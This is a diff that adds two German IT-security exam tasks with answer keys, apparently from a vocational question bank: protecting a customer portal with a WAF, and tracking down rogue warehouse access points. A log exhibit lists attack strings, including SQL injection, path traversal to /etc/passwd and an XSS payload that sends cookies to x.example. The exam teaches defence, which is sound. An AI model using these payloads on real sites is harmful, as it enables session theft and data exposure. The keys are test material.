@@ -22854,6 +22854,601 @@
      }
     ]
    }
+  },
+  {
+   "kennung": "si_b2_u9006",
+   "fachrichtung": "si",
+   "bereich": "b2",
+   "thema": "IT-Sicherheit",
+   "neu": true,
+   "firma": "Versicherungsmakler Schirmwerk",
+   "ausgangssituation": [
+    "Der Versicherungsmakler Schirmwerk betreibt ein Kundenportal, in dem Kunden nach der Anmeldung Verträge ansehen und Schäden melden. Das Portal steht in der DMZ und wird bisher nur durch einen Paketfilter geschützt.",
+    "Im Protokoll des Webservers fallen verdächtige Anfragen auf (Anlage 1). Vor das Portal soll ein Reverse Proxy mit einer Web Application Firewall (WAF) gestellt werden."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "tabelle",
+     "titel": "Auszug aus dem Protokoll des Webservers",
+     "spalten": [
+      "Zeile",
+      "Anfrage"
+     ],
+     "zeilen": [
+      [
+       "1",
+       "GET /vertraege?nr=1' OR '1'='1"
+      ],
+      [
+       "2",
+       "POST /schaden  Feld beschreibung: <script>document.location='http://x.example/?c='+document.cookie</script>"
+      ],
+      [
+       "3",
+       "GET /download?datei=../../../../etc/passwd"
+      ],
+      [
+       "4",
+       "POST /login  340 Anfragen in 1 Minute von 203.0.113.25, jedes Mal ein anderes Passwort"
+      ],
+      [
+       "5",
+       "GET /admin/config.bak, GET /backup.zip, GET /.git/config, GET /phpinfo.php ... 1.200 verschiedene Pfade in 2 Sekunden von 198.51.100.7"
+      ]
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Kundenportal mit Reverse Proxy und Web Application Firewall schützen",
+    "punkte": 30,
+    "einleitung": [
+     "Sie planen den Schutz des Kundenportals."
+    ],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie zwei Unterschiede zwischen dem vorhandenen Paketfilter und einer WAF."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 6
+      },
+      "loesung": [
+       "Der Paketfilter prüft nur Adressen, Ports und Protokolle (Schicht 3 und 4); er lässt jede Anfrage an Port 443 durch, egal was sie enthält.",
+       "Die WAF prüft den Inhalt der HTTP-Anfragen (Schicht 7), z. B. Parameter, Formularfelder und Kopfzeilen, und erkennt so Angriffe auf die Webanwendung.",
+       "Andere fachlich richtige Antworten sind gleichwertig."
+      ],
+      "hinweise": [
+       {
+        "text": "je richtiger Unterschied mit Erläuterung, z. B. Paketfilter prüft nur Adressen, Ports und Protokolle",
+        "punkte": 2
+       },
+       {
+        "text": "je richtiger Unterschied mit Erläuterung, z. B. WAF prüft den Inhalt der HTTP-Anfragen",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "ergaenzen",
+      "text": [
+       "Ergänzen Sie für jede Zeile aus Anlage 1 die Art des Angriffs."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Zeile",
+        "Art des Angriffs"
+       ],
+       "zeilen": [
+        [
+         "1",
+         {
+          "loesung": [
+           "SQL-Injection",
+           "SQL-Einschleusung"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "2",
+         {
+          "loesung": [
+           "Cross-Site-Scripting (XSS)",
+           "XSS",
+           "Cross-Site-Scripting"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "3",
+         {
+          "loesung": [
+           "Path Traversal (Verzeichnisdurchlauf)",
+           "Path Traversal",
+           "Verzeichnisdurchlauf"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "4",
+         {
+          "loesung": [
+           "Brute-Force-Angriff auf die Anmeldung",
+           "Brute Force",
+           "Passwort-Raten"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "5",
+         {
+          "loesung": [
+           "automatisierter Schwachstellenscan",
+           "Schwachstellenscan",
+           "Scan nach versteckten Dateien"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "anlagen": [
+       "1"
+      ],
+      "loesung": [
+       "1 SQL-Injection, 2 XSS, 3 Path Traversal, 4 Brute Force, 5 Schwachstellenscan"
+      ]
+     },
+     {
+      "nr": "ca",
+      "operator": "berechnen",
+      "text": [
+       "Das Portal erhält 450.000 Zugriffe pro Tag. Für einen Zugriff legt die WAF im Protokoll einen Eintrag mit 800 Byte an; die Einträge werden 90 Tage aufbewahrt. Berechnen Sie den Speicherbedarf in GB (1 GB = 1.000.000.000 Byte). Runden Sie auf eine Nachkommastelle."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "GB",
+       "ergebnis": 32.4,
+       "toleranz": 0.05,
+       "punkte_ergebnis": 2
+      },
+      "loesung": [
+       "450.000 · 800 Byte = 360.000.000 Byte pro Tag",
+       "360.000.000 Byte · 90 = 32.400.000.000 Byte = 32,4 GB"
+      ],
+      "hinweise": [
+       {
+        "text": "Tagesmenge mit der Aufbewahrungsdauer multipliziert",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "cb",
+      "operator": "nennen",
+      "text": [
+       "Nennen Sie drei Sicherheits-Kopfzeilen (HTTP-Header), die der Reverse Proxy in jede Antwort einfügen kann."
+      ],
+      "punkte": 3,
+      "angaben": 3,
+      "antwort": {
+       "form": "angaben"
+      },
+      "loesung": [
+       "Strict-Transport-Security (HSTS)",
+       "Content-Security-Policy",
+       "X-Frame-Options",
+       "X-Content-Type-Options",
+       "Referrer-Policy",
+       "Zulässig sind die Angaben der Musterlösung oder gleichwertige."
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie zwei Maßnahmen im Portal, die die Konten der Kunden gegen den Angriff aus Zeile 4 schützen, auch wenn der Angreifer viele verschiedene IP-Adressen nutzt."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 8
+      },
+      "anlagen": [
+       "1"
+      ],
+      "loesung": [
+       "Zwei-Faktor-Anmeldung (z. B. Code aus einer App): Ein erratenes Passwort allein genügt nicht mehr für den Zugang.",
+       "Neue Passwörter werden gegen Listen bekannter, bereits veröffentlichter Passwörter geprüft und dann abgelehnt.",
+       "Auch richtig: nach mehreren Fehlversuchen je Konto die Anmeldung verzögern und den Kunden benachrichtigen; Bot-Erkennung bei auffälligen Anmeldungen.",
+       "Andere fachlich richtige Antworten sind gleichwertig."
+      ],
+      "hinweise": [
+       {
+        "text": "je richtige Maßnahme mit Beschreibung, z. B. Zwei-Faktor-Anmeldung, ein erratenes Passwort genügt nicht",
+        "punkte": 3
+       },
+       {
+        "text": "je richtige Maßnahme mit Beschreibung, z. B. Prüfung neuer Passwörter gegen Listen bekannter Passwörter",
+        "punkte": 3
+       }
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "erlaeutern",
+      "text": [
+       "Für die Portalsoftware wird eine Sicherheitslücke bekannt, das Update des Herstellers erscheint erst in zwei Wochen. Erläutern Sie in zwei Punkten, wie die WAF diese Zeit überbrückt und warum das Update trotzdem eingespielt werden muss."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 8
+      },
+      "loesung": [
+       "Virtuelles Patchen: Auf der WAF wird eine Regel angelegt, die Anfragen mit dem Angriffsmuster der Lücke blockiert, bevor sie das Portal erreichen.",
+       "Die Lücke bleibt im Portal bestehen. Angreifer können die Regel mit abgewandelten Anfragen umgehen, und bei einer Fehlkonfiguration der WAF ist das Portal ungeschützt; nur das Update beseitigt die Ursache."
+      ],
+      "hinweise": [
+       {
+        "text": "eine Regel auf der WAF blockiert Anfragen mit dem Angriffsmuster der Lücke (virtuelles Patchen)",
+        "punkte": 3
+       },
+       {
+        "text": "die Lücke bleibt bestehen und die Regel kann umgangen werden, nur das Update beseitigt die Ursache",
+        "punkte": 3
+       }
+      ]
+     },
+     {
+      "nr": "f",
+      "operator": "begruenden",
+      "text": [
+       "Begründen Sie, warum der Webserver des Portals nach der Umstellung nur noch Verbindungen vom Reverse Proxy annehmen darf."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "Sonst könnte ein Angreifer den Webserver direkt über seine Adresse ansprechen und die WAF umgehen; alle Prüfungen der WAF wären dann wirkungslos."
+      ],
+      "hinweise": [
+       {
+        "text": "sonst wird die WAF durch direkten Zugriff auf den Webserver umgangen",
+        "punkte": 3
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "si_b2_u9007",
+   "fachrichtung": "si",
+   "bereich": "b2",
+   "thema": "IT-Sicherheit",
+   "neu": true,
+   "firma": "Saatguthandel Kornwiege",
+   "ausgangssituation": [
+    "Der Saatguthandel Kornwiege betreibt in seiner Lagerhalle (90 m × 60 m) ein WLAN mit der SSID LAGER-FUNK für die Handscanner. Die Anmeldung erfolgt mit WPA3-Enterprise; die eigenen Access Points stehen mit ihrer BSSID in der Inventarliste.",
+    "Mehrere Handscanner haben sich in letzter Zeit mit einem unbekannten Funknetz verbunden. Ein Funkscan mit einem Notebook ergab die Einträge in Anlage 1."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "tabelle",
+     "titel": "Ergebnis des Funkscans in der Lagerhalle",
+     "spalten": [
+      "Eintrag",
+      "SSID",
+      "BSSID",
+      "Sicherheit",
+      "Signal",
+      "Im Inventar"
+     ],
+     "zeilen": [
+      [
+       "1",
+       "LAGER-FUNK",
+       "3C:A8:2A:10:4F:01",
+       "WPA3-Enterprise",
+       "−52 dBm",
+       "ja"
+      ],
+      [
+       "2",
+       "LAGER-FUNK",
+       "02:1B:77:E4:90:3C",
+       "WPA2-Personal",
+       "−48 dBm",
+       "nein"
+      ],
+      [
+       "3",
+       "Bäckerei-Gäste",
+       "F0:9F:C2:55:12:A7",
+       "WPA2-Personal",
+       "−86 dBm",
+       "nein"
+      ],
+      [
+       "4",
+       "Drucker-Halle",
+       "C8:3A:35:7D:21:0E",
+       "WPA2-Personal",
+       "−41 dBm",
+       "nein (Heimrouter)"
+      ]
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Fremde Access Points in einer Lagerhalle finden und abwehren",
+    "punkte": 30,
+    "einleitung": [
+     "Sie untersuchen das Funknetz der Lagerhalle."
+    ],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie zwei Gefahren, die von fremden Access Points für das Firmennetz ausgehen."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 6
+      },
+      "loesung": [
+       "Ein von Beschäftigten an eine Netzwerkdose angeschlossener Access Point öffnet eine Hintertür: Über sein meist schwach gesichertes Funknetz gelangt man an der Firewall vorbei direkt ins interne Netz.",
+       "Ein Angreifer-Access-Point mit der gleichen SSID lockt die Handscanner an; er kann Anmeldedaten abgreifen und den Verkehr mitlesen oder verändern (Man-in-the-Middle).",
+       "Andere fachlich richtige Antworten sind gleichwertig."
+      ],
+      "hinweise": [
+       {
+        "text": "je richtige Gefahr mit Erläuterung, z. B. angeschlossener Access Point als Hintertür ins interne Netz",
+        "punkte": 2
+       },
+       {
+        "text": "je richtige Gefahr mit Erläuterung, z. B. Access Point mit gleicher SSID greift Anmeldedaten ab",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "ba",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie für jeden Eintrag aus Anlage 1, ob er eine Gefahr für das Firmennetz ist."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Eintrag",
+        "Gefahr (ja/nein)"
+       ],
+       "zeilen": [
+        [
+         "1",
+         {
+          "loesung": [
+           "nein"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "2",
+         {
+          "loesung": [
+           "ja"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "3",
+         {
+          "loesung": [
+           "nein"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "4",
+         {
+          "loesung": [
+           "ja"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "anlagen": [
+       "1"
+      ],
+      "loesung": [
+       "1 nein (eigener Access Point laut Inventar), 2 ja (gleiche SSID, nicht im Inventar, nur WPA2-Personal), 3 nein (Nachbarnetz, schwaches Signal, andere SSID), 4 ja (starkes Signal in der Halle, Heimrouter, nicht im Inventar)"
+      ]
+     },
+     {
+      "nr": "bb",
+      "operator": "begruenden",
+      "text": [
+       "Ein Kollege schlägt vor, die SSID LAGER-FUNK nicht mehr auszustrahlen (versteckte SSID). Begründen Sie, warum das gegen den Eintrag 2 nicht schützt."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "anlagen": [
+       "1"
+      ],
+      "loesung": [
+       "Die SSID steht weiter in den Anfragen der Handscanner und lässt sich mitlesen. Der Angreifer kennt sie also trotzdem und kann sie mit seinem Access Point nachbilden; die Handscanner suchen dann sogar aktiv nach ihr."
+      ],
+      "hinweise": [
+       {
+        "text": "die SSID lässt sich aus den Anfragen der Handscanner mitlesen und nachbilden",
+        "punkte": 3
+       }
+      ]
+     },
+     {
+      "nr": "ca",
+      "operator": "berechnen",
+      "text": [
+       "Ein Sensor zur Funküberwachung prüft nacheinander 13 Kanäle im 2,4-GHz-Band und 19 Kanäle im 5-GHz-Band und bleibt je Kanal 250 ms. Berechnen Sie die Zeit für einen vollständigen Durchlauf in Sekunden."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "s",
+       "ergebnis": 8,
+       "toleranz": 0,
+       "punkte_ergebnis": 2
+      },
+      "loesung": [
+       "13 + 19 = 32 Kanäle",
+       "32 · 250 ms = 8.000 ms = 8 s"
+      ],
+      "hinweise": [
+       {
+        "text": "Kanäle beider Bänder zusammengezählt",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "cb",
+      "operator": "berechnen",
+      "text": [
+       "Ein Sensor deckt eine Fläche von 1.200 m² ab. Berechnen Sie, wie viele Sensoren für die ganze Lagerhalle nötig sind. Runden Sie auf ganze Sensoren auf."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "Sensoren",
+       "ergebnis": 5,
+       "toleranz": 0,
+       "punkte_ergebnis": 2
+      },
+      "loesung": [
+       "90 m · 60 m = 5.400 m²",
+       "5.400 m² / 1.200 m² = 4,5, aufgerundet 5 Sensoren"
+      ],
+      "hinweise": [
+       {
+        "text": "Fläche der Halle berechnet",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie zwei Schritte, mit denen Sie das Gerät von Eintrag 4 finden und vom Netz trennen."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 8
+      },
+      "loesung": [
+       "Mit dem Notebook oder einem Peilgerät die Signalstärke an mehreren Stellen messen und sich dem stärksten Signal nähern, bis das Gerät gefunden ist.",
+       "In den MAC-Adresstabellen der Switches die MAC-Adresse des Geräts suchen, den Switchport bestimmen und ihn abschalten; das Gerät sicherstellen und den Fund dokumentieren.",
+       "Auch richtig: Herstellerkennung (OUI) der BSSID nutzen, um nach einem Heimrouter dieses Herstellers zu suchen.",
+       "Andere fachlich richtige Antworten sind gleichwertig."
+      ],
+      "hinweise": [
+       {
+        "text": "je richtiger Schritt mit Beschreibung, z. B. Signalstärke an mehreren Stellen messen und dem stärksten Signal folgen",
+        "punkte": 3
+       },
+       {
+        "text": "je richtiger Schritt mit Beschreibung, z. B. MAC-Adresse in den Switchtabellen suchen und den Port abschalten",
+        "punkte": 3
+       }
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "erlaeutern",
+      "text": [
+       "Das Überwachungssystem könnte fremde Access Points automatisch bekämpfen, indem es Abmelde-Rahmen (Deauthentication) an deren Geräte sendet. Erläutern Sie zwei Gründe, warum Sie diese Funktion abgeschaltet lassen."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 6
+      },
+      "loesung": [
+       "Der Funkverkehr fremder Netze, z. B. des Nachbarbetriebs in Eintrag 3, darf nicht gestört werden; das ist rechtlich unzulässig.",
+       "Bei geschützten Verwaltungsrahmen (PMF, Pflicht bei WPA3) wirken gefälschte Abmelde-Rahmen nicht; die Funktion wiegt in falscher Sicherheit.",
+       "Auch richtig: Fehlerkennungen würden eigene oder harmlose Geräte vom Netz werfen.",
+       "Andere fachlich richtige Antworten sind gleichwertig."
+      ],
+      "hinweise": [
+       {
+        "text": "je richtiger Grund mit Erläuterung, z. B. Störung fremder Funknetze ist rechtlich unzulässig",
+        "punkte": 2
+       },
+       {
+        "text": "je richtiger Grund mit Erläuterung, z. B. bei geschützten Verwaltungsrahmen (PMF) wirkungslos",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "f",
+      "operator": "nennen",
+      "text": [
+       "Nennen Sie drei Regeln zu Funkgeräten, die in die Richtlinie für die Beschäftigten aufgenommen werden."
+      ],
+      "punkte": 3,
+      "angaben": 3,
+      "antwort": {
+       "form": "angaben"
+      },
+      "loesung": [
+       "keine eigenen Access Points oder Router an das Firmennetz anschließen",
+       "keinen Hotspot am Firmengerät einschalten, während es mit dem Firmennetz verbunden ist",
+       "neue Funkgeräte nur über die IT beschaffen und anschließen lassen",
+       "unbekannte Funknetze mit Firmennamen sofort der IT melden",
+       "Handscanner nur mit dem Firmen-WLAN verbinden",
+       "Zulässig sind die Angaben der Musterlösung oder gleichwertige."
+      ]
+     }
+    ]
+   }
   }
  ]
 }
